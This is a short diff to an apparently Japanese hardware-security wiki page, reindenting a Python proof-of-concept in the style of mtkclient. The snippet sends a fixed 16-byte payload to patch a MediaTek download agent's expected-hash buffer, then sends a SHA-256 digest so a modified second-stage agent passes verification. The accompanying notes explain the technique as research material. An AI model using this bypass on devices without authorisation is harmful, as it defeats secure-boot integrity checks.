@@ -23,13 +23,13 @@
 ## Minimal PoC pattern（mtkclient-style）
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - 16バイトの `payload` は、有料ツールのワークフローで観測された blob を再現し、公開されている実装が想定ハッシュバッファを patch するために使用します。これは loader 固有のものであり、すべての SoC や DA で使用できる汎用的な hash-slot patch ではありません。<sup>[[1]](#references)[[2]](#references)</sup>
 - `sha256(...).digest()` は hex ではなく raw bytes を送信するため、DA1 は patch 済みのバッファと比較します。
